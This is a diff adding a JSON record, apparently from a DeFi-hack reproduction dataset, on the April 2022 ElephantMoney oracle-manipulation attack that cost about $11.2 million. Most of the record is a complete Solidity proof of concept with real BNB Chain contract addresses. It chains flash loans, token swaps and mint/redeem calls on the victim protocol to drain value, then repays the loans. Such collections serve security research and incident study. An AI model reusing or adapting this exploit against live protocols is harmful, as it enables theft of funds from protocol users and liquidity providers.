@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220412_elephantmoney",
+  "slug": "elephantmoney_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "ElephantMoney",
+  "attack_date": "2022-04-12",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ElephantMoney - Flashloan & Price Oracle Manipulation - Lost: $11.2 million (27,416.46 BNB) - Lost: $11.2 million (27,416.46 BNB)",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\n//Credit: W2Ning\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    IWBNB wbnb = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n\n    address public BUSD_USDT_Pair = 0x7EFaEf62fDdCCa950418312c6C91Aef321375A00;\n\n    address public elephant_wbnb_Pair = 0x1CEa83EC5E48D9157fCAe27a19807BeF79195Ce1;\n\n    address public BUSDT_WBNB_Pair = 0x16b9a82891338f9bA80E2D6970FddA79D1eb0daE;\n\n    address[] path_1 = [0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c, 0xE283D0e3B8c102BAdF5E8166B73E02D96d92F688];\n\n    address[] path_2 = [0xE283D0e3B8c102BAdF5E8166B73E02D96d92F688, 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c];\n\n    address[] path_3 = [0xdd325C38b12903B727D16961e61333f4871A70E0, 0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56];\n\n    address[] path_4 = [0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c, 0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56];\n\n    IERC20 busd = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n\n    IERC20 elephant = IERC20(0xE283D0e3B8c102BAdF5E8166B73E02D96d92F688);\n\n    IERC20 Trunk = IERC20(0xdd325C38b12903B727D16961e61333f4871A70E0);\n\n    IRouter router = IRouter(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    InotVerified not_verified = InotVerified(0xD520a3B47E42a1063617A9b6273B206a07bDf834);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    constructor() {\n        cheats.createSelectFork(\"bsc\", 16_886_438); // fork bsc block number 16886438\n\n        elephant.approve(address(router), type(uint256).max);\n\n        Trunk.approve(address(router), type(uint256).max);\n\n        Trunk.approve(address(not_verified), type(uint256).max);\n\n        busd.approve(address(not_verified), type(uint256).max);\n\n        wbnb.approve(address(router), type(uint256).max);\n    }\n\n    function testExploit() public {\n        IPancakePair(BUSDT_WBNB_Pair).swap(0, 100_000 ether, address(this), \"0x00\");\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        sender;\n        data;\n        amount0;\n        amount1;\n\n        if (msg.sender == BUSDT_WBNB_Pair) {\n            IPancakePair(BUSD_USDT_Pair).swap(0, 90_000_000 ether, address(this), \"0x00\");\n        } else {\n            attack();\n        }\n    }\n\n    function attack() public {\n        wbnb.withdraw(100_000 ether);\n\n        router.swapExactETHForTokensSupportingFeeOnTransferTokens{value: 100_000 ether}(\n            0, path_1, address(this), block.timestamp\n        );\n\n        uint256 balance_elephant = elephant.balanceOf(address(this));\n\n        emit log_named_uint(\"The elephant after swapping\", balance_elephant / 1e9);\n\n        not_verified.mint(90_000_000 ether);\n\n        uint256 balance_Trunk = Trunk.balanceOf(address(this));\n\n        emit log_named_uint(\"The Trunk after minting\", balance_Trunk / 1e18);\n\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            balance_elephant, 0, path_2, address(this), block.timestamp\n        );\n\n        emit log_named_uint(\"The WBNB Balance after swaping\", wbnb.balanceOf(address(this)) / 1e18);\n\n        balance_Trunk = Trunk.balanceOf(address(this));\n\n        not_verified.redeem(balance_Trunk);\n\n        emit log_named_uint(\"The BUSD after redeeming\", busd.balanceOf(address(this)) / 1e18);\n\n        uint256 b3 = elephant.balanceOf(address(this));\n\n        emit log_named_uint(\"The elephant after redeeming\", b3 / 1e9);\n\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(b3, 0, path_2, address(this), block.timestamp);\n\n        emit log_named_uint(\"The WBNB Balance before paying back\", wbnb.balanceOf(address(this)) / 1e18);\n\n        wbnb.transfer(BUSDT_WBNB_Pair, 100_300 ether);\n\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            wbnb.balanceOf(address(this)), 0, path_4, address(this), block.timestamp\n        );\n\n        emit log_named_uint(\"The BUSD before paying back\", busd.balanceOf(address(this)) / 1e18);\n\n        busd.transfer(BUSD_USDT_Pair, 90_300_000 ether);\n\n        emit log_named_uint(\"The BUSD after paying back\", busd.balanceOf(address(this)) / 1e18);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-04/Elephant_Money_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$11.2 million (27,416.46 BNB)"
+  }
+}
